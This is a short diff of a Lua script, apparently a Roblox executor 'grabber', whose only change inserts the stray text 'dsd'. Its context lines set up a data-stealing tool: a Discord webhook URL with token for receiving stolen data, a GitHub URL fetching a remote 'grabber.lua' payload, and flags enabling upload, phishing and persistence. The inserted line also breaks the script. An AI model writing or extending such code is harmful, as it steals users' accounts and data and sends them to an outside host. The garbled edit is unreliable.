@@ -1,6 +1,6 @@
 --// g.lua
 if getgenv()._grab then return end getgenv()._grab = true
-
+dsd
 local W1  = "https://discord.com/api/webhooks/1580762422933856307/OWau3SW2r2R4xLojywNHNBMIwB4_v-NsmpR0_AAf94MihqudsaXiz-EYHaAPm_4QMcFS"
 local S2  = "https://raw.githubusercontent.com/TESToz30/data/refs/heads/main/grabber.lua"
 local UPLOAD, PHISH, PERSIST = true, true, true
